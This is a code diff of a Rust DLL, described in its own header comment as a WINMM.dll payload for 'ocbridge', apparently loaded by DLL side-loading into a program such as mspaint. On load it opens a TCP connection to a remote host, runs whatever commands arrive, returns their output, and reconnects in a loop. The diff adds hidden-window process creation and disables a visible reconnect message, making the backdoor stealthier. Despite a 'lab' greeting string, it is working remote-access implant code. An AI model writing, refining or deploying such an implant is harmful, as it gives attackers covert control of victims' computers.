@@ -1,27 +1,22 @@
-// shim.rs — clean Rust port of shim.cpp
 // WINMM.dll payload for ocbridge: connects to the phone, receives base64
 // commands, executes them via cmd.exe, returns base64-encoded output.
 
 #![allow(non_snake_case)]
 #![cfg(windows)]
 use shlex;
-use std::cell::{Cell, RefCell};
 use std::ffi::c_void;
 use std::io::{Read, Write};
-use std::mem::MaybeUninit;
 use std::net::{TcpStream, ToSocketAddrs};
-use std::process::{Command, exit};
-use std::sync::{Arc, LazyLock, Mutex, RwLock};
-use std::time::Duration;
+use std::os::windows::process::CommandExt;
+use std::process::Command;
 use std::{fs, thread};
+use windows_sys::Win32::System::Threading::{CREATE_NO_WINDOW, DETACHED_PROCESS};
 
 use windows_sys::Win32::Foundation::HINSTANCE;
 use windows_sys::Win32::System::LibraryLoader::DisableThreadLibraryCalls;
 use windows_sys::Win32::System::SystemServices::DLL_PROCESS_ATTACH;
 
 const MARK: &str = "CAND:mspaint_winmm:";
-
-static STREAM: LazyLock<RwLock<Option<TcpStream>>> = LazyLock::new(|| RwLock::default());
 
 // --- Helpers ---
 
@@ -45,40 +40,35 @@ fn get_gateway() -> Option<String> {
     None
 }
 
-fn run_and_reply_command(cmd: String) -> String {
+fn run_and_reply_command(cmd: String) -> Vec<u8> {
     let tmp_dir = ".\\tmp";
     let _ = fs::create_dir_all(tmp_dir);
 
     let Some(lex) = shlex::split(&cmd) else {
-        return format!("{}ERROR: {}", MARK, "invalid command");
+        return format!("{}ERROR: {}", MARK, "invalid command").into();
     };
 
     let Some((bin, args)) = lex.split_first() else {
-        return format!("{}ERROR: {}", MARK, "invalid command");
+        return format!("{}ERROR: {}", MARK, "invalid command").into();
     };
 
-    let output = Command::new(bin).args(args).output();
+    let output = Command::new(bin)
+        .args(args)
+        .creation_flags(CREATE_NO_WINDOW)
+        .output();
 
     let reply = match output {
         Ok(o) => {
-            let mut result = String::from(MARK);
-            result.push_str(&String::from_utf8_lossy(&o.stdout));
-            result.push_str("\n--stderr--\n");
-            result.push_str(&String::from_utf8_lossy(&o.stderr));
+            let mut result: Vec<u8> = MARK.into();
+            result.extend(&o.stdout);
+            result.extend(b"\n--stderr--\n");
+            result.extend(&o.stderr);
             result
         }
-        Err(e) => format!("{}ERROR: {}", MARK, e),
+        Err(e) => format!("{}ERROR: {}", MARK, e).into(),
     };
 
     reply
-}
-
-fn run_and_reply_command_stream(cmd: String) -> bool {
-    let reply = run_and_reply_command(cmd);
-    return send_all(
-        &mut STREAM.write().unwrap().as_mut().unwrap(),
-        &reply.into_bytes(),
-    );
 }
 
 fn bridge_session() {
@@ -109,29 +99,26 @@ fn bridge_session() {
         }
     };
 
-    {
-        let mut stream = match TcpStream::connect(socket_addr) {
-            Ok(s) => s,
-            Err(e) => {
-                eprintln!("Connect failed: {}", e);
-                return;
-            }
-        };
-        // Greet
-        if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
+    let mut stream = match TcpStream::connect(socket_addr) {
+        Ok(s) => s,
+        Err(e) => {
+            eprintln!("Connect failed: {}", e);
             return;
         }
-        *STREAM.write().unwrap() = Some(stream);
+    };
+    // Greet
+    if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
+        return;
     }
 
     // Serve commands
     let mut cmd_buf = vec![0u8; 0x1000000];
     loop {
         // stream.read blocks until a new request is ready.
-        let size = match STREAM.read().unwrap().as_ref().unwrap().read(&mut cmd_buf) {
+        let size = match stream.read(&mut cmd_buf) {
             Ok(0) => continue,
             Ok(n) => n,
-            Err(e) => {
+            Err(_e) => {
                 return;
             }
         };
@@ -140,9 +127,8 @@ fn bridge_session() {
             let lossy = String::from_utf8_lossy(&cmd_buf[..size]).into_owned();
             lossy.trim_end_matches(['\r', '\n']).to_string()
         };
-
-        run_and_reply_command_stream(cmd_str);
-        //thread::spawn(|| run_and_reply_command_stream(cmd_str));
+        let reply = run_and_reply_command(cmd_str);
+        send_all(&mut stream, &reply);
     }
 }
 
@@ -157,7 +143,7 @@ pub extern "system" fn DllMain(inst: HINSTANCE, reason: u32, _reserved: *mut c_v
     thread::spawn(|| {
         loop {
             bridge_session();
-            let _ = win_msgbox::information::<win_msgbox::Okay>("I will reconnect!").show();
+            //let _ = win_msgbox::information::<win_msgbox::Okay>("I will reconnect!").show();
         }
     });
     return 1;
